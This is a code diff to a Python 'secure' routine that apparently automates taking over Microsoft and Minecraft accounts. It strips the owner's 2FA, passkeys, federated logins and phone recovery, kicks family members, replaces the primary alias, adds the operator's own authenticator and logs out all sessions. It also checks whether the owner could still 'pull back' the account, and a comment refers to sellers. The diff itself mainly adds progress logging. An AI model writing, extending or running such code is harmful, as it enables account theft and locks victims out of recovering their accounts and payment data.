@@ -384,6 +384,12 @@ async def secure(
                 account_info["minecraft"].get("gamertag"),
             )
 
+    _mc = account_info.get("minecraft") or {}
+    _progress(
+        f"Minecraft: {_mc.get('name') or 'No Minecraft'} "
+        f"({_mc.get('method') or 'unknown'})"
+    )
+
     if embed_verify:
         from securing.account_filters import is_embed_verify_no_minecraft
 
@@ -445,14 +451,23 @@ async def secure(
             home_token=verification_tokens.get("home"),
         )
         if isinstance(left, dict):
+            kicked = int(left.get("kicked") or 0)
+            did_leave = bool(left.get("left"))
             account_info["microsoft"]["family_leave"] = {
-                "kicked": int(left.get("kicked") or 0),
-                "left": bool(left.get("left")),
+                "kicked": kicked,
+                "left": did_leave,
                 "error": left.get("error"),
             }
             remaining = left.get("remaining")
             if left.get("attempted") and isinstance(remaining, list):
                 family = {**family, "members": remaining}
+            if kicked or did_leave:
+                _progress(
+                    f"Family: kicked {kicked} member(s), left family: "
+                    f"{'yes' if did_leave else 'no'}"
+                )
+            elif left.get("attempted"):
+                _progress("Family: no removable members found")
     except Exception as exc:
         log.warning("leave_family soft-fail: %s", exc)
         print(f"[!] - leave_family skipped ({exc.__class__.__name__})")
@@ -476,6 +491,17 @@ async def secure(
         "canceled":   subscriptions.get("canceled") or [],
         "commercial": subscriptions.get("commercial") or [],
     }
+    _subs = account_info["microsoft"]["subscriptions"]
+    _progress(
+        "Purchases/subscriptions recorded: "
+        f"{len(_subs['active'])} active, {len(_subs['canceled'])} canceled, "
+        f"{len(_subs['commercial'])} commercial "
+        f"(total {len(_subs['active']) + len(_subs['canceled']) + len(_subs['commercial'])})"
+    )
+    _progress(
+        f"Payment cards: found {len(account_info['microsoft']['cards'])} "
+        "(recorded in account details)"
+    )
     
     await get_amrp(session, t) if t else None
     if t:
@@ -484,10 +510,12 @@ async def secure(
     _progress("Preparing recovery code and 2FA settings…")
     # 2FA
     if apicanary:
-        await remove_2fa(session, apicanary)
+        disabled_2fa = await remove_2fa(session, apicanary)
+        _progress(f"2FA: {'disabled' if disabled_2fa else 'not present or not disabled'}")
     else:
         print("[!] - Skipping remove_2fa (no apiCanary)")
         log.warning("skipping remove_2fa — no apiCanary")
+        _progress("2FA: skipped (no apiCanary)")
 
     ms = account_info.get("microsoft") or {}
     existing_recovery = ms.get("recovery_code")
@@ -699,9 +727,21 @@ async def secure(
                 fed = await remove_fed_cred(session, apicanary)
                 if isinstance(fed, dict):
                     account_info["microsoft"]["fed_cred_removed"] = fed.get("removed") or []
+                    _detected = fed.get("detected") or []
+                    _removed = fed.get("removed") or []
+                    _failed = fed.get("failed") or []
+                    if _detected:
+                        _progress(
+                            f"Federated sign-ins: found {len(_detected)} — "
+                            f"removed {len(_removed)}"
+                            + (f", failed {len(_failed)}" if _failed else "")
+                        )
+                    else:
+                        _progress("Federated sign-ins: none found")
             except Exception as exc:
                 log.warning("remove_fed_cred soft-fail: %s", exc)
                 print(f"[!] - remove_fed_cred skipped ({exc.__class__.__name__})")
+                _progress(f"Federated sign-ins: check failed ({exc.__class__.__name__})")
             # Wipe foreign proofs / passkeys (iCloud Keychain, Samsung Pass,
             # Google Password Manager via RemovePasskey) / auth apps —
             # keep OUR recovery security email.
@@ -719,8 +759,22 @@ async def secure(
                 account_info["microsoft"]["passkeys_removed"] = int(
                     wipe.get("passkeys_removed") or 0
                 )
+                _progress(
+                    f"Security proofs/keys: removed {int(wipe.get('deleted') or 0)} "
+                    f"(passkeys {int(wipe.get('passkeys_removed') or 0)}, "
+                    f"FIDO {int(wipe.get('fido_removed') or 0)}), "
+                    f"kept {int(wipe.get('kept') or 0)} security email(s)"
+                )
+                if wipe.get("saw_sms"):
+                    _progress(
+                        "SMS/phone proof: found — remaining: "
+                        f"{'yes' if wipe.get('has_sms_proof') else 'no'}"
+                    )
+                else:
+                    _progress("SMS/phone proof: none found")
             else:
                 account_info["microsoft"]["has_sms_proof"] = False
+                _progress("Security proofs: removal result unavailable")
         else:
             print("[!] - Skipping remove_zyger/remove_fed_cred/remove_proof (no apiCanary)")
             account_info["microsoft"]["has_sms_proof"] = None
@@ -728,17 +782,30 @@ async def secure(
         _progress("Removing launcher connections and Microsoft devices…")
         # Third Party Launchers (Minecraft, Prism)
         try:
-            await remove_services(session)
+            svc_result = await remove_services(session, on_progress=on_progress)
+            account_info["microsoft"]["app_accesses_removed"] = (
+                (svc_result or {}).get("removed") or []
+            )
         except Exception as exc:
             log.warning("remove_services soft-fail: %s", exc)
             print(f"[!] - remove_services skipped ({exc.__class__.__name__})")
+            _progress(f"App accesses: removal failed ({exc.__class__.__name__})")
 
         # Remove Microsoft Devices
         try:
-            await remove_devices(session, verification_tokens["devices"], devices)
+            dev_result = await remove_devices(
+                session,
+                verification_tokens["devices"],
+                devices,
+                on_progress=on_progress,
+            )
+            account_info["microsoft"]["devices_unlinked"] = (
+                (dev_result or {}).get("removed") or []
+            )
         except Exception as exc:
             log.warning("remove_devices soft-fail: %s", exc)
             print(f"[!] - remove_devices skipped ({exc.__class__.__name__})")
+            _progress(f"Devices: unlink failed ({exc.__class__.__name__})")
 
         # Seed login email before alias replace (updated only if MakePrimary wins)
         if main_email:
@@ -781,6 +848,7 @@ async def secure(
                 account_info["microsoft"]["primary_alias_replaced"] = True
                 # Still strip foreign aliases (old outlook / gmail / etc.)
                 print("[~] - Removing foreign aliases while keeping primary")
+                _progress(f"Primary alias already set: {current_primary}")
             else:
                 print("[~] - Changing Primary Alias")
                 if requested_local:
@@ -838,6 +906,7 @@ async def secure(
                     if changed:
                         account_info["microsoft"]["email"] = f"{primaryEmail}@outlook.com"
                         account_info["microsoft"]["primary_alias_replaced"] = True
+                        _progress(f"Primary alias changed: {primaryEmail}@outlook.com")
                         break
                     # Detect sunny we already parked on the account
                     if not requested_local:
@@ -914,6 +983,7 @@ async def secure(
                         f"{max_alias_attempts} attempts (keeping {kept}; "
                         f"last tried {last_local}@outlook.com)"
                     )
+                    _progress(f"Primary alias change failed — kept {kept}")
         else:
             account_info["microsoft"]["primary_alias_replaced"] = None
 
@@ -1007,6 +1077,7 @@ async def secure(
                 security_email=_proof_email(ms_now, our_domain=domain),
                 account_email=ms_now.get("original_email") or ms_now.get("email"),
                 password=strip_unverified(ms_now.get("password")),
+                on_progress=on_progress,
             )
         except Exception as exc:
             logging.warning("delete_aliases soft-skip: %s", exc)
@@ -1027,8 +1098,15 @@ async def secure(
                     force_if_unverified=True,
                     force_if_bad=True,
                 )
+                _pwd_now = str((account_info.get("microsoft") or {}).get("password") or "")
+                _progress(
+                    "Password: verified"
+                    if "UNVERIFIED" not in _pwd_now
+                    else "Password: could not be verified"
+                )
         except Exception as exc:
             logging.warning("force password soft-skip: %s", exc)
+            _progress(f"Password verification failed ({exc.__class__.__name__})")
 
         # Add Authenticator
         if enable_2fa:
@@ -1037,24 +1115,34 @@ async def secure(
                 auth = await add_authenticator(session)
                 account_info["microsoft"]["auth_secret"] = auth
                 print(f"[+] - Added Authenticator ({auth})")
+                _progress("Authenticator 2FA: added")
             except Exception as exc:
                 log.exception("add_authenticator failed")
                 print(f"[X] - Failed to add authenticator: {exc.__class__.__name__}: {exc}")
                 account_info["microsoft"]["auth_secret"] = "Failed"
+                _progress(f"Authenticator 2FA: failed ({exc.__class__.__name__})")
         else:
             print("[~] - enable_2fa is off — skipping authenticator")
+            _progress("Authenticator 2FA: not enabled")
 
         # Logout all devices (non-fatal — proxy ConnectTimeout here used to abort
         # an otherwise fully secured account and return a false failure to sellers).
         if apicanary:
             _progress("Logging out all devices…")
             try:
-                await logout_all(session, apicanary)
+                logged_out = await logout_all(session, apicanary)
+                _progress(
+                    "Sessions: logged out all devices"
+                    if logged_out
+                    else "Sessions: logout-all failed"
+                )
             except Exception as exc:
                 logging.warning("logout_all soft-skip: %s", exc)
                 print(f"[~] - Skipping logout_all ({exc.__class__.__name__})")
+                _progress(f"Sessions: logout-all failed ({exc.__class__.__name__})")
         else:
             print("[!] - Skipping logout_all (no apiCanary)")
+            _progress("Sessions: logout-all skipped (no apiCanary)")
 
         _progress("Checking phone/SMS recovery flags…")
         # Phone pullback probe — HasPhone can stay 1 even when smsProofs is empty
@@ -1078,13 +1166,17 @@ async def secure(
                     print(
                         "[!] - HasPhone=1 after proof wipe — SMS/ACSR pullback still possible"
                     )
+                    _progress("Phone recovery flag: present")
                 else:
                     print("[+] - HasPhone cleared (no phone recovery flag)")
+                    _progress("Phone recovery flag: clear")
             else:
                 account_info["microsoft"]["has_phone"] = None
+                _progress("Phone recovery flag: unknown (no email)")
         except Exception as exc:
             logging.warning("HasPhone probe soft-skip: %s", exc)
             account_info["microsoft"]["has_phone"] = None
+            _progress(f"Phone recovery flag: check failed ({exc.__class__.__name__})")
         
     _progress("Finalizing secure result…")
     print("[+] - Account has been secured")
